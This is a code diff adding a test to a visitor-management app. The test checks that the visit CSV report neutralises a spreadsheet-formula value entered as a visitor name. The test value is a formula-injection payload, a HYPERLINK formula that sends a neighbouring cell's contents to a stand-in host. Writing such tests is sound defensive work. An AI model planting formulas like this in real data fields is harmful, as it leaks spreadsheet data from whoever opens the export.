@@ -76,3 +76,17 @@ def test_device_form_pdf(client, db):
     db.flush()
     r = client.get(f"/api/v1/visits/{v.id}/device-form.pdf", headers=h)
     assert r.status_code == 200 and r.content.startswith(b"%PDF") and r.headers["content-type"] == "application/pdf"
+
+
+def test_csv_neutralises_formulas_from_kiosk_input(client, db):
+    from app.visitors.models import Visitor
+
+    v = make_visit(db, start_date=date(2026, 10, 20), status="APPROVED")
+    db.get(Visitor, v.visitor_id).name = '=HYPERLINK("http://x/?"&A2,"klik")'
+    db.flush()
+    r = client.get(
+        "/api/v1/reports/visits.csv",
+        params={"from": "2026-10-01", "to": "2026-10-31"},
+        headers=auth_header(make_user(db, "SEKSI_PKL")),
+    )
+    assert "'=HYPERLINK" in r.text and ",=HYPERLINK" not in r.text and '"=HYPERLINK' not in r.text
